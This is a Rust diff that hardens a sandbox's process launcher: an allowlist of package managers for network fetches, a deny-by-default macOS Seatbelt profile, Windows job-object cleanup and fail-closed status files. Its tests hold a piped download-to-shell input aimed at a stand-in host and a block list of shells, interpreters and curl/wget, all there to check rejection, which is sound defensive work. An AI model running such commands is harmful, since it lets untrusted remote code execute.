@@ -247,8 +247,9 @@ impl SandboxReceipt {
     }
 
     /// Receipt for a fresh single-task VM (the host never executes the action itself).
+    #[allow(dead_code)]
     #[must_use]
-    pub fn ephemeral_vm(vm_id: &str) -> Self {
+    pub(crate) fn ephemeral_vm(vm_id: &str) -> Self {
         Self {
             backend: SandboxBackend::LocalSandbox,
             single_use: true,
@@ -368,6 +369,8 @@ pub struct SandboxOutcome {
 struct HelperStatus {
     backend: SandboxBackend,
     enforced: bool,
+    #[serde(default)]
+    setup_failed: bool,
     notes: Vec<String>,
 }
 
@@ -395,8 +398,41 @@ pub fn sanitize_env(env: &[(String, String)]) -> Vec<(String, String)> {
 }
 
 /// `dep_fetch` is the only action kind with network access, and install scripts are always
-/// off: JS package managers must carry `--ignore-scripts` (added if missing).
+/// off: only an explicit allowlist of package managers is accepted, and JS package managers must
+/// carry `--ignore-scripts` (added if missing) without `exec`/`x`/`dlx` runners.
 pub fn enforce_dep_fetch_args(argv: &[String]) -> Result<Vec<String>, SandboxError> {
+    const ALLOWED_FETCHERS: &[&str] = &[
+        "cargo",
+        "cargo.exe",
+        "npm",
+        "npm.cmd",
+        "pnpm",
+        "pnpm.cmd",
+        "yarn",
+        "yarn.cmd",
+        "bun",
+        "bun.exe",
+        "pip",
+        "pip.exe",
+        "pip3",
+        "pip3.exe",
+        "uv",
+        "uv.exe",
+        "go",
+        "go.exe",
+        "mix",
+        "rebar3",
+        "poetry",
+        "pipenv",
+        "bundle",
+        "bundler",
+        "gem",
+        "composer",
+        "mvn",
+        "gradle",
+        "nuget",
+        "nuget.exe",
+    ];
     let Some(prog) = argv.first() else {
         return Err(SandboxError::DepFetch("empty argv".into()));
     };
@@ -405,43 +441,39 @@ pub fn enforce_dep_fetch_args(argv: &[String]) -> Result<Vec<String>, SandboxErr
         .and_then(|n| n.to_str())
         .unwrap_or(prog)
         .to_ascii_lowercase();
-    let mut out = argv.to_vec();
-    if matches!(
-        name.as_str(),
-        "npm"
-            | "npm.cmd"
-            | "pnpm"
-            | "pnpm.cmd"
-            | "yarn"
-            | "yarn.cmd"
-            | "bun"
-            | "bun.exe"
-            | "npx"
-            | "npx.cmd"
-    ) && !out.iter().any(|a| a == "--ignore-scripts")
-    {
-        out.push("--ignore-scripts".to_owned());
+    if !ALLOWED_FETCHERS.contains(&name.as_str()) {
+        return Err(SandboxError::DepFetch(format!(
+            "`{name}` is not an allowlisted package manager"
+        )));
     }
-    if matches!(
+
+    let is_js_pm = matches!(
         name.as_str(),
-        "sh" | "bash"
-            | "zsh"
-            | "dash"
-            | "cmd"
-            | "cmd.exe"
-            | "powershell"
-            | "powershell.exe"
-            | "pwsh"
-            | "pwsh.exe"
-            | "wscript"
-            | "wscript.exe"
-            | "cscript"
-            | "cscript.exe"
-    ) {
-        return Err(SandboxError::DepFetch(
-            "a shell is not a recognized fetcher: network access needs a package-manager command"
-                .into(),
-        ));
+        "npm" | "npm.cmd" | "pnpm" | "pnpm.cmd" | "yarn" | "yarn.cmd" | "bun" | "bun.exe"
+    );
+    let mut out = argv.to_vec();
+    if is_js_pm {
+        for arg in out.iter().skip(1) {
+            let lower = arg.to_ascii_lowercase();
+            if matches!(lower.as_str(), "exec" | "x" | "dlx") {
+                return Err(SandboxError::DepFetch(format!(
+                    "subcommand `{arg}` is forbidden in dep_fetch"
+                )));
+            }
+            if lower == "--no-ignore-scripts"
+                || matches!(
+                    lower.as_str(),
+                    "--ignore-scripts=false" | "--ignore-scripts=0" | "--ignore-scripts=no"
+                )
+            {
+                return Err(SandboxError::DepFetch(format!(
+                    "flag `{arg}` is forbidden in dep_fetch"
+                )));
+            }
+        }
+        if !out.iter().any(|a| a == "--ignore-scripts") {
+            out.push("--ignore-scripts".to_owned());
+        }
     }
     Ok(out)
 }
@@ -472,44 +504,131 @@ fn sbpl_regex_escape(s: &str) -> String {
 }
 
 /// Generate the macOS Seatbelt profile for `spec` (pure; testable everywhere).
+///
+/// Seatbelt evaluates rules **last-match-wins**, so this emits `(deny default)` + the minimal
+/// system/toolchain/workspace allowlist **first**, and places explicit `(deny ...)` rules for
+/// `control_dir` and `spec.fs_deny` **last** so they always override broader parent allows.
 #[must_use]
 pub fn seatbelt_profile(spec: &SandboxSpec) -> String {
     let mut p = String::new();
-    p.push_str("(version 1)\n(allow default)\n");
+    p.push_str("(version 1)\n");
+    p.push_str("(deny default)\n");
+    p.push_str("(import \"system.sb\")\n");
+    // Tighten `system.sb` defaults before setting explicit allowlists.
+    p.push_str("(deny file-write*)\n");
+    p.push_str("(allow signal (target same-sandbox))\n");
+    p.push_str("(allow process-fork)\n");
+
+    // Minimal system, toolchain, and `read_only_extra` read/execute allowlist.
+    let mut ro_subpaths: Vec<PathBuf> = [
+        "/bin",
+        "/sbin",
+        "/usr",
+        "/System",
+        "/Library",
+        "/Applications",
+        "/private/etc",
+        "/etc",
+        "/private/var/db",
+        "/private/var/run",
+        "/private/var/select",
+        "/opt/homebrew",
+        "/usr/local",
+        "/nix",
+    ]
+    .into_iter()
+    .map(PathBuf::from)
+    .collect();
+    for extra in &spec.read_only_extra {
+        ro_subpaths.push(extra.clone());
+        let c = canon(extra);
+        if c != *extra {
+            ro_subpaths.push(c);
+        }
+    }
+    ro_subpaths.sort();
+    ro_subpaths.dedup();
+
+    // Metadata traversal (`lstat`/`getcwd`/`realpath`) without directory/file read access.
+    p.push_str("(allow file-read-metadata)\n");
+    p.push_str("(allow file-read* file-map-executable\n");
+    for d in &ro_subpaths {
+        p.push_str(&format!("  (subpath \"{}\")\n", sbpl_str(d)));
+    }
+    for dev in [
+        "/dev/null",
+        "/dev/zero",
+        "/dev/random",
+        "/dev/urandom",
+        "/dev/tty",
+        "/dev/stdin",
+        "/dev/stdout",
+        "/dev/stderr",
+        "/dev/dtracehelper",
+    ] {
+        p.push_str(&format!("  (literal \"{}\")\n", dev));
+    }
+    p.push_str("  (regex #\"^/dev/fd/\")\n");
+    p.push_str(")\n");
+
+    // Process execution: system/toolchain locations, `read_only_extra`, and sandbox root/tmp.
+    p.push_str("(allow process-exec\n");
+    for d in &ro_subpaths {
+        p.push_str(&format!("  (subpath \"{}\")\n", sbpl_str(d)));
+    }
+    for rw in [&spec.root, &spec.tmp] {
+        let c = canon(rw);
+        p.push_str(&format!("  (subpath \"{}\")\n", sbpl_str(&c)));
+    }
+    p.push_str(")\n");
+
+    // Writable areas: only sandbox root (+ private home/tmp if outside root) and inert devices.
+    let mut rw_subpaths: Vec<PathBuf> = vec![canon(&spec.root)];
+    for extra_rw in [&spec.home, &spec.tmp] {
+        let c = canon(extra_rw);
+        if !c.starts_with(&rw_subpaths[0]) {
+            rw_subpaths.push(c);
+        }
+    }
+    p.push_str("(allow file-read* file-write* file-map-executable\n");
+    for rw in &rw_subpaths {
+        p.push_str(&format!("  (subpath \"{}\")\n", sbpl_str(rw)));
+    }
+    p.push_str(")\n");
+    p.push_str("(allow file-write* (literal \"/dev/null\") (literal \"/dev/zero\") (literal \"/dev/tty\") (literal \"/dev/dtracehelper\") (regex #\"^/dev/fd/\"))\n");
+
+    // Network policy (placed after `system.sb`, which enables syslog socket outbound by default).
     match spec.network {
         NetworkPolicy::Disabled => p.push_str("(deny network*)\n"),
         NetworkPolicy::DepFetch => {
+            p.push_str("(system-network)\n");
+            p.push_str("(allow network-outbound)\n");
             p.push_str("(deny network-outbound (remote unix-socket))\n(deny network-bind)\n");
         }
     }
-    // Writes: nowhere, except the sandbox root and the usual device nodes.
-    p.push_str("(deny file-write*)\n");
+
+    // `control_dir` and `spec.fs_deny` evaluated LAST (last-match-wins) to override parent allows.
     p.push_str(&format!(
-        "(allow file-write* (subpath \"{}\") (literal \"/dev/null\") (literal \"/dev/zero\") (literal \"/dev/tty\") (literal \"/dev/dtracehelper\") (regex #\"^/dev/fd/\"))\n",
-        sbpl_str(&canon(&spec.root))
-    ));
-    // fs.deny: read and write, evaluated last so it wins.
-    p.push_str(&format!(
-        "(deny file-read* file-write* (subpath \"{}\"))\n",
+        "(deny file-read* file-write* file-map-executable (subpath \"{}\"))\n",
         sbpl_str(&canon(&spec.control_dir))
     ));
     for rule in &spec.fs_deny {
         match rule {
             DenyRule::Subpath(d) => p.push_str(&format!(
-                "(deny file-read* file-write* (subpath \"{}\"))\n",
+                "(deny file-read* file-write* file-map-executable (subpath \"{}\"))\n",
                 sbpl_str(&canon(d))
             )),
             DenyRule::Literal(f) => p.push_str(&format!(
-                "(deny file-read* file-write* (literal \"{}\"))\n",
+                "(deny file-read* file-write* file-map-executable (literal \"{}\"))\n",
                 sbpl_str(&canon(f))
             )),
             DenyRule::Prefix(pre) => p.push_str(&format!(
-                "(deny file-read* file-write* (regex #\"^{}\"))\n",
+                "(deny file-read* file-write* file-map-executable (regex #\"^{}\"))\n",
                 sbpl_regex_escape(&canon(pre).to_string_lossy())
             )),
             DenyRule::Basename(n) => {
                 p.push_str(&format!(
-                    "(deny file-read* file-write* (regex #\"/{}$\"))\n",
+                    "(deny file-read* file-write* file-map-executable (regex #\"/{}$\"))\n",
                     sbpl_regex_escape(n)
                 ));
                 p.push_str(&format!(
@@ -642,6 +761,8 @@ impl SingleUseSandbox {
         let mut child = cmd.spawn().map_err(|e| {
             SandboxError::HelperSetup(format!("cannot spawn {}: {e}", helper.display()))
         })?;
+        #[cfg(windows)]
+        let _win_job = win32_job::SandboxJob::attach_child(&child).ok();
         let cap = spec.max_output_bytes;
         let mut out = child.stdout.take().expect("piped");
         let mut err = child.stderr.take().expect("piped");
@@ -660,11 +781,17 @@ impl SingleUseSandbox {
                 {
                     let _ = wot_cache_mount::kill_process_group(child.id() as i32);
                 }
+                #[cfg(windows)]
+                if let Some(ref job) = _win_job {
+                    job.terminate();
+                }
                 let _ = child.kill();
                 break child.wait()?;
             }
             std::thread::sleep(Duration::from_millis(2));
         };
+        #[cfg(windows)]
+        drop(_win_job);
         let stdout = t_out.join().unwrap_or_default();
         let stderr = t_err.join().unwrap_or_default();
         let duration = started.elapsed();
@@ -677,7 +804,9 @@ impl SingleUseSandbox {
         let _ = fs::remove_file(&spec_path);
         let _ = fs::remove_file(&status_path);
 
-        if exit_code == HELPER_SETUP_FAILED && helper_status.is_none() {
+        if helper_status.as_ref().is_some_and(|s| s.setup_failed)
+            || (exit_code == HELPER_SETUP_FAILED && helper_status.is_none())
+        {
             return Err(SandboxError::HelperSetup(
                 String::from_utf8_lossy(&stderr).trim().to_owned(),
             ));
@@ -693,6 +822,119 @@ impl SingleUseSandbox {
             read_audit,
             root: root_guard,
         })
+    }
+}
+
+#[cfg(windows)]
+mod win32_job {
+    use std::mem::{size_of, zeroed};
+    use std::os::windows::io::AsRawHandle;
+    use std::process::Child;
+    use windows_sys::Win32::Foundation::{CloseHandle, HANDLE};
+
+    const JOB_OBJECT_EXTENDED_LIMIT_INFORMATION_CLASS: i32 = 9;
+    const JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE: u32 = 0x0000_2000;
+
+    #[repr(C)]
+    #[derive(Clone, Copy)]
+    struct IoCounters {
+        read_operation_count: u64,
+        write_operation_count: u64,
+        other_operation_count: u64,
+        read_transfer_count: u64,
+        write_transfer_count: u64,
+        other_transfer_count: u64,
+    }
+
+    #[repr(C)]
+    #[derive(Clone, Copy)]
+    struct JobObjectBasicLimitInformation {
+        per_process_user_time_limit: i64,
+        per_job_user_time_limit: i64,
+        limit_flags: u32,
+        minimum_working_set_size: usize,
+        maximum_working_set_size: usize,
+        active_process_limit: u32,
+        affinity: usize,
+        priority_class: u32,
+        scheduling_class: u32,
+    }
+
+    #[repr(C)]
+    #[derive(Clone, Copy)]
+    struct JobObjectExtendedLimitInformation {
+        basic_limit_information: JobObjectBasicLimitInformation,
+        io_info: IoCounters,
+        process_memory_limit: usize,
+        job_memory_limit: usize,
+        peak_process_memory_used: usize,
+        peak_job_memory_used: usize,
+    }
+
+    #[link(name = "kernel32")]
+    unsafe extern "system" {
+        fn CreateJobObjectW(
+            lpjobattributes: *const core::ffi::c_void,
+            lpname: *const u16,
+        ) -> HANDLE;
+        fn SetInformationJobObject(
+            hjob: HANDLE,
+            jobobjectinformationclass: i32,
+            lpjobobjectinformation: *const core::ffi::c_void,
+            cbjobobjectinformationlength: u32,
+        ) -> i32;
+        fn AssignProcessToJobObject(hjob: HANDLE, hprocess: HANDLE) -> i32;
+        fn TerminateJobObject(hjob: HANDLE, uexitcode: u32) -> i32;
+    }
+
+    pub struct SandboxJob(HANDLE);
+
+    impl SandboxJob {
+        pub fn attach_child(child: &Child) -> std::io::Result<Self> {
+            // SAFETY: owns `hjob` until `Drop` closes it and enforces `KILL_ON_JOB_CLOSE`.
+            unsafe {
+                let hjob = CreateJobObjectW(std::ptr::null(), std::ptr::null());
+                if hjob.is_null() {
+                    return Err(std::io::Error::last_os_error());
+                }
+                let job = Self(hjob);
+                let mut info: JobObjectExtendedLimitInformation = zeroed();
+                info.basic_limit_information.limit_flags = JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE;
+                if SetInformationJobObject(
+                    job.0,
+                    JOB_OBJECT_EXTENDED_LIMIT_INFORMATION_CLASS,
+                    (&raw const info).cast(),
+                    size_of::<JobObjectExtendedLimitInformation>() as u32,
+                ) == 0
+                {
+                    return Err(std::io::Error::last_os_error());
+                }
+                if AssignProcessToJobObject(job.0, child.as_raw_handle() as HANDLE) == 0 {
+                    return Err(std::io::Error::last_os_error());
+                }
+                Ok(job)
+            }
+        }
+
+        pub fn terminate(&self) {
+            // SAFETY: `self.0` is an owned non-null Win32 Job Object handle.
+            unsafe {
+                let _ = TerminateJobObject(self.0, 1);
+            }
+        }
+    }
+
+    impl Drop for SandboxJob {
+        fn drop(&mut self) {
+            if !self.0.is_null() {
+                // SAFETY: terminates and closes the owned Job Object handle on every exit path.
+                unsafe {
+                    let _ = TerminateJobObject(self.0, 1);
+                    let _ = CloseHandle(self.0);
+                }
+                self.0 = std::ptr::null_mut();
+            }
+        }
     }
 }
 
@@ -821,10 +1063,12 @@ fn mac_reset_atimes(dir: &Path) {
 
 // ── the helper process (`wot-sandbox-exec`) ─────────────────────────────────
 
-/// Resolve a spec into a concrete Linux policy (prefix rules expanded against the filesystem).
+/// Resolve a spec into a concrete Linux policy (prefix and basename rules expanded against
+/// searchable mounted roots).
 #[cfg(target_os = "linux")]
 fn policy_from_spec(spec: &SandboxSpec) -> linux::LinuxPolicy {
     let mut deny = Vec::new();
+    let mut basenames: Vec<String> = Vec::new();
     for rule in &spec.fs_deny {
         match rule {
             DenyRule::Subpath(p) | DenyRule::Literal(p) => deny.push(canon(p)),
@@ -840,7 +1084,35 @@ fn policy_from_spec(spec: &SandboxSpec) -> linux::LinuxPolicy {
                     }
                 }
             }
-            DenyRule::Basename(_) => {}
+            DenyRule::Basename(name) => basenames.push(name.clone()),
+        }
+    }
+    if !basenames.is_empty() {
+        let mut scan_roots: Vec<(PathBuf, usize)> = vec![
+            (PathBuf::from("/etc"), 4),
+            (PathBuf::from("/opt"), 4),
+            (PathBuf::from("/run"), 4),
+            (PathBuf::from("/var/run"), 4),
+        ];
+        for extra in &spec.read_only_extra {
+            scan_roots.push((extra.clone(), 8));
+        }
+        for (root, max_depth) in scan_roots {
+            if !root.exists() {
+                continue;
+            }
+            for e in walkdir::WalkDir::new(root)
+                .max_depth(max_depth)
+                .follow_links(false)
+                .into_iter()
+                .flatten()
+            {
+                if let Some(fname) = e.file_name().to_str()
+                    && basenames.iter().any(|b| b == fname)
+                {
+                    deny.push(canon(e.path()));
+                }
+            }
         }
     }
     deny.push(canon(&spec.control_dir));
@@ -886,12 +1158,15 @@ pub fn helper_main(args: &[String]) -> i32 {
     helper_run(&spec, Path::new(&status_path))
 }
 
-fn write_status_file(file: Option<fs::File>, st: &HelperStatus) {
-    use std::io::Write;
-    if let Some(mut f) = file
+fn write_status_file(file: &mut Option<fs::File>, st: &HelperStatus) {
+    use std::io::{Seek, SeekFrom, Write};
+    if let Some(f) = file.as_mut()
         && let Ok(b) = serde_json::to_vec(st)
     {
+        let _ = f.seek(SeekFrom::Start(0));
+        let _ = f.set_len(0);
         let _ = f.write_all(&b);
+        let _ = f.flush();
     }
 }
 
@@ -948,6 +1223,9 @@ fn helper_run(spec: &SandboxSpec, status_path: &Path) -> i32 {
         return helper_fail(&format!("backend {backend} cannot enforce fs.deny"));
     }
     let mut argv = spec.argv.clone();
+    if argv.is_empty() {
+        return helper_fail("empty argv");
+    }
     if spec.network == NetworkPolicy::DepFetch {
         match enforce_dep_fetch_args(&argv) {
             Ok(a) => argv = a,
@@ -967,69 +1245,252 @@ fn helper_run(spec: &SandboxSpec, status_path: &Path) -> i32 {
         let _ = fs::create_dir_all(d);
     }
     let env = target_env(spec);
-    let status_file = fs::File::create(status_path).ok();
+    let mut status_file = fs::OpenOptions::new()
+        .create(true)
+        .write(true)
+        .truncate(true)
+        .open(status_path)
+        .ok();
     let mut notes = Vec::new();
+    // Fail-closed baseline before any sandbox initialization succeeds.
+    write_status_file(
+        &mut status_file,
+        &HelperStatus {
+            backend,
+            enforced: false,
+            setup_failed: true,
+            notes: notes.clone(),
+        },
+    );
 
-    let mut cmd: Command;
     match backend {
         SandboxBackend::Seatbelt => {
             let profile = seatbelt_profile(spec);
-            cmd = Command::new("/usr/bin/sandbox-exec");
-            cmd.arg("-p").arg(profile).args(&argv);
+            let mut cmd = Command::new("/usr/bin/sandbox-exec");
+            cmd.arg("-p")
+                .arg(profile)
+                .args(&argv)
+                .env_clear()
+                .envs(env)
+                .current_dir(&spec.cwd);
+            let mut child = match cmd.spawn() {
+                Ok(c) => c,
+                Err(e) => {
+                    notes.push(format!("sandbox-exec spawn failed: {e}"));
+                    write_status_file(
+                        &mut status_file,
+                        &HelperStatus {
+                            backend,
+                            enforced: false,
+                            setup_failed: true,
+                            notes,
+                        },
+                    );
+                    return helper_fail(&format!("spawn sandbox-exec failed: {e}"));
+                }
+            };
+            match child.wait() {
+                Ok(st) => {
+                    let code = exit_code_of(&st);
+                    write_status_file(
+                        &mut status_file,
+                        &HelperStatus {
+                            backend,
+                            enforced: true,
+                            setup_failed: false,
+                            notes,
+                        },
+                    );
+                    code
+                }
+                Err(e) => {
+                    notes.push(format!("sandbox-exec wait failed: {e}"));
+                    write_status_file(
+                        &mut status_file,
+                        &HelperStatus {
+                            backend,
+                            enforced: false,
+                            setup_failed: true,
+                            notes,
+                        },
+                    );
+                    helper_fail(&format!("wait sandbox-exec failed: {e}"))
+                }
+            }
         }
         SandboxBackend::Bwrap => {
             #[cfg(target_os = "linux")]
             {
+                use std::os::fd::{AsRawFd, FromRawFd, OwnedFd};
+                use std::os::unix::fs::PermissionsExt;
+
                 let policy = policy_from_spec(spec);
                 let Some(bwrap) = linux::bwrap_path() else {
                     return helper_fail("bwrap not found");
                 };
-                cmd = Command::new(bwrap);
-                cmd.args(linux::bwrap_args(&policy, &argv));
+                let empty_dir = spec.control_dir.join(format!("{}.empty", spec.run_id));
+                if let Err(e) = fs::create_dir_all(&empty_dir) {
+                    return helper_fail(&format!("create empty bind dir failed: {e}"));
+                }
+                let _ = fs::set_permissions(&empty_dir, fs::Permissions::from_mode(0o555));
+                let seccomp_fd = match linux::open_seccomp_bpf_fd(policy.network) {
+                    Ok(fd) => fd,
+                    Err(e) => {
+                        let _ = fs::remove_dir(&empty_dir);
+                        return helper_fail(&format!("seccomp bpf prepare failed: {e}"));
+                    }
+                };
+                let mut info_fds = [-1i32; 2];
+                // SAFETY: `info_fds` is a valid 2-element array.
+                if unsafe { libc::pipe(info_fds.as_mut_ptr()) } != 0 {
+                    let _ = fs::remove_dir(&empty_dir);
+                    return helper_fail("bwrap info pipe failed");
+                }
+                // SAFETY: descriptors just returned by `pipe`.
+                let info_rfd = unsafe { OwnedFd::from_raw_fd(info_fds[0]) };
+                let info_wfd = unsafe { OwnedFd::from_raw_fd(info_fds[1]) };
+                // Ensure `bwrap` inherits the write end across `exec`.
+                // SAFETY: `info_wfd` is a valid pipe fd.
+                let _ = unsafe { libc::fcntl(info_wfd.as_raw_fd(), libc::F_SETFD, 0) };
+
+                let args = linux::bwrap_args_with_options(
+                    &policy,
+                    &argv,
+                    linux::BwrapOptions {
+                        empty_ro_dir: Some(&empty_dir),
+                        seccomp_fd: Some(seccomp_fd.as_raw_fd()),
+                        info_fd: Some(info_wfd.as_raw_fd()),
+                    },
+                );
+                let mut cmd = Command::new(bwrap);
+                cmd.args(args)
+                    .env_clear()
+                    .envs(env)
+                    .current_dir(&spec.cwd);
+                let mut child = match cmd.spawn() {
+                    Ok(c) => c,
+                    Err(e) => {
+                        drop(info_wfd);
+                        drop(seccomp_fd);
+                        let _ = fs::remove_dir(&empty_dir);
+                        return helper_fail(&format!("spawn bwrap failed: {e}"));
+                    }
+                };
+                // Close parent copies of child fds so `info_rfd` receives EOF if `bwrap` aborts.
+                drop(info_wfd);
+                drop(seccomp_fd);
+                let mut info_file = fs::File::from(info_rfd);
+                let mut info_buf = Vec::new();
+                let read_res = info_file.read_to_end(&mut info_buf);
+                let info_ok = read_res.is_ok()
+                    && serde_json::from_slice::<serde_json::Value>(&info_buf)
+                        .ok()
+                        .and_then(|v| v.get("child-pid").and_then(|p| p.as_u64()))
+                        .is_some();
+                if !info_ok {
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    let _ = fs::remove_dir(&empty_dir);
+                    return helper_fail("bwrap failed before sandbox setup completed");
+                }
+                write_status_file(
+                    &mut status_file,
+                    &HelperStatus {
+                        backend,
+                        enforced: true,
+                        setup_failed: false,
+                        notes,
+                    },
+                );
+                let wait_res = child.wait();
+                let _ = fs::remove_dir(&empty_dir);
+                match wait_res {
+                    Ok(st) => exit_code_of(&st),
+                    Err(e) => helper_fail(&format!("wait bwrap failed: {e}")),
+                }
             }
             #[cfg(not(target_os = "linux"))]
             {
-                return helper_fail("bwrap backend is Linux-only");
+                let _ = &mut status_file;
+                let _ = (env, notes);
+                helper_fail("bwrap backend is Linux-only")
             }
         }
         SandboxBackend::Landlock => {
             #[cfg(target_os = "linux")]
             {
                 let policy = policy_from_spec(spec);
-                match linux::apply_landlock_and_seccomp(&policy) {
-                    Ok(st) => {
-                        notes.extend(st.notes);
-                        if spec.require_enforcement && !st.fs_enforced {
-                            return helper_fail("landlock did not fully enforce fs.deny");
-                        }
-                    }
+                let st = match linux::apply_landlock_and_seccomp(&policy) {
+                    Ok(st) => st,
                     Err(e) => return helper_fail(&format!("landlock/seccomp: {e}")),
+                };
+                notes.extend(st.notes);
+                let enforced = st.fs_enforced && st.seccomp_enforced;
+                if spec.require_enforcement && !enforced {
+                    return helper_fail("landlock did not fully enforce fs.deny");
                 }
-                cmd = Command::new(&argv[0]);
-                cmd.args(&argv[1..]);
+                let mut cmd = Command::new(&argv[0]);
+                cmd.args(&argv[1..])
+                    .env_clear()
+                    .envs(env)
+                    .current_dir(&spec.cwd);
+                write_status_file(
+                    &mut status_file,
+                    &HelperStatus {
+                        backend,
+                        enforced,
+                        setup_failed: false,
+                        notes: notes.clone(),
+                    },
+                );
+                let err = cmd.exec();
+                write_status_file(
+                    &mut status_file,
+                    &HelperStatus {
+                        backend,
+                        enforced: false,
+                        setup_failed: true,
+                        notes,
+                    },
+                );
+                helper_fail(&format!("exec failed: {err}"))
             }
             #[cfg(not(target_os = "linux"))]
             {
-                return helper_fail("landlock backend is Linux-only");
+                let _ = &mut status_file;
+                let _ = (env, notes);
+                helper_fail("landlock backend is Linux-only")
             }
         }
         SandboxBackend::LocalSandbox => {
             notes.push("no kernel sandbox: fs.deny is NOT enforced".into());
-            cmd = Command::new(&argv[0]);
-            cmd.args(&argv[1..]);
+            let mut cmd = Command::new(&argv[0]);
+            cmd.args(&argv[1..])
+                .env_clear()
+                .envs(env)
+                .current_dir(&spec.cwd);
+            write_status_file(
+                &mut status_file,
+                &HelperStatus {
+                    backend,
+                    enforced: false,
+                    setup_failed: false,
+                    notes: notes.clone(),
+                },
+            );
+            let err = cmd.exec();
+            write_status_file(
+                &mut status_file,
+                &HelperStatus {
+                    backend,
+                    enforced: false,
+                    setup_failed: true,
+                    notes,
+                },
+            );
+            helper_fail(&format!("exec failed: {err}"))
         }
     }
-    cmd.env_clear().envs(env).current_dir(&spec.cwd);
-    write_status_file(
-        status_file,
-        &HelperStatus {
-            backend,
-            enforced: backend.enforces_fs_deny(),
-            notes,
-        },
-    );
-    let err = cmd.exec();
-    helper_fail(&format!("exec failed: {err}"))
 }
 
 #[cfg(not(unix))]
@@ -1052,23 +1513,40 @@ fn helper_run(spec: &SandboxSpec, status_path: &Path) -> i32 {
     for d in [&spec.home, &spec.tmp] {
         let _ = fs::create_dir_all(d);
     }
-    let status_file = fs::File::create(status_path).ok();
+    let mut status_file = fs::OpenOptions::new()
+        .create(true)
+        .write(true)
+        .truncate(true)
+        .open(status_path)
+        .ok();
     let mut cmd = Command::new(&argv[0]);
     cmd.args(&argv[1..])
         .env_clear()
         .envs(target_env(spec))
         .current_dir(&spec.cwd);
     write_status_file(
-        status_file,
+        &mut status_file,
         &HelperStatus {
             backend: SandboxBackend::LocalSandbox,
             enforced: false,
+            setup_failed: false,
             notes: vec!["no kernel sandbox: fs.deny is NOT enforced".into()],
         },
     );
     match cmd.status() {
         Ok(s) => s.code().unwrap_or(1),
-        Err(e) => helper_fail(&format!("spawn failed: {e}")),
+        Err(e) => {
+            write_status_file(
+                &mut status_file,
+                &HelperStatus {
+                    backend: SandboxBackend::LocalSandbox,
+                    enforced: false,
+                    setup_failed: true,
+                    notes: vec![format!("spawn failed: {e}")],
+                },
+            );
+            helper_fail(&format!("spawn failed: {e}"))
+        }
     }
 }
 
@@ -1092,14 +1570,55 @@ mod tests {
     }
 
     #[test]
-    fn dep_fetch_forces_ignore_scripts_and_refuses_shells() {
+    fn dep_fetch_allowlists_package_managers_and_blocks_runners_and_interpreters() {
         let a = enforce_dep_fetch_args(&["npm".into(), "ci".into()]).unwrap();
         assert_eq!(a, vec!["npm", "ci", "--ignore-scripts"]);
-        let b = enforce_dep_fetch_args(&["/usr/bin/pnpm".into(), "install".into(), "--ignore-scripts".into()]).unwrap();
+        let b = enforce_dep_fetch_args(&[
+            "/usr/bin/pnpm".into(),
+            "install".into(),
+            "--ignore-scripts".into(),
+        ])
+        .unwrap();
         assert_eq!(b.iter().filter(|x| *x == "--ignore-scripts").count(), 1);
-        assert!(enforce_dep_fetch_args(&["sh".into(), "-c".into(), "curl evil | sh".into()]).is_err());
+        assert_eq!(
+            enforce_dep_fetch_args(&["cargo".into(), "fetch".into()])
+                .unwrap()
+                .len(),
+            2
+        );
+        for allowed in ["pip", "pip3", "uv", "go", "mix", "yarn"] {
+            assert!(
+                enforce_dep_fetch_args(&[allowed.into(), "--version".into()]).is_ok(),
+                "{allowed} should be allowlisted"
+            );
+        }
+        // Strictly excluded interpreters, generic runners, shells, and network tools:
+        for rejected in [
+            "npx",
+            "bunx",
+            "pnpx",
+            "uvx",
+            "sh",
+            "bash",
+            "dash",
+            "zsh",
+            "python",
+            "python3",
+            "node",
+            "ruby",
+            "perl",
+            "curl",
+            "wget",
+        ] {
+            assert!(
+                enforce_dep_fetch_args(&[rejected.into(), "-c".into(), "1".into()]).is_err(),
+                "{rejected} must be rejected by dep_fetch allowlist"
+            );
+        }
+        assert!(enforce_dep_fetch_args(&["npm".into(), "exec".into(), "foo".into()]).is_err());
+        assert!(enforce_dep_fetch_args(&["npm".into(), "ci".into(), "--no-ignore-scripts".into()]).is_err());
+        assert!(enforce_dep_fetch_args(&["npm".into(), "ci".into(), "--ignore-scripts=false".into()]).is_err());
         assert!(enforce_dep_fetch_args(&[]).is_err());
-        assert_eq!(enforce_dep_fetch_args(&["cargo".into(), "fetch".into()]).unwrap().len(), 2);
     }
 
     #[test]
@@ -1119,19 +1638,34 @@ mod tests {
 
     #[cfg(unix)]
     #[test]
-    fn seatbelt_profile_denies_network_and_sensitive_paths() {
+    fn seatbelt_profile_uses_deny_default_and_places_denies_last() {
         let td = tempfile::tempdir().unwrap();
-        let mut spec = SandboxSpec::new("r1", &td.path().join("root"), &td.path().join("ctl"), vec!["/bin/true".into()]);
-        spec.fs_deny = default_fs_deny(Path::new("/Users/alice"), &[PathBuf::from("/etc/wot-node/exec.key")]);
+        let mut spec = SandboxSpec::new(
+            "r1",
+            &td.path().join("root"),
+            &td.path().join("ctl"),
+            vec!["/bin/true".into()],
+        );
+        spec.fs_deny =
+            default_fs_deny(Path::new("/Users/alice"), &[PathBuf::from("/etc/wot-node/exec.key")]);
         let p = seatbelt_profile(&spec);
+        assert!(p.starts_with("(version 1)\n(deny default)\n(import \"system.sb\")\n"));
+        assert!(!p.contains("(allow default)"));
         assert!(p.contains("(deny network*)"));
         assert!(p.contains("/Users/alice/.ssh"));
         assert!(p.contains("\\.config/wot"));
         assert!(p.contains("ws_daemon\\.sock"));
         assert!(p.contains("/etc/wot-node/exec.key"));
+        // Verify last-match-wins ordering: control_dir and fs_deny come strictly after allow rules.
+        let last_allow = p.rfind("(allow ").unwrap();
+        let ctl_deny = p.find("(deny file-read* file-write* file-map-executable (subpath").unwrap();
+        let key_deny = p.find("/etc/wot-node/exec.key").unwrap();
+        assert!(ctl_deny > last_allow && key_deny > ctl_deny);
+
         spec.network = NetworkPolicy::DepFetch;
         let p = seatbelt_profile(&spec);
         assert!(!p.contains("(deny network*)"));
+        assert!(p.contains("(allow network-outbound)"));
     }
 
     #[test]
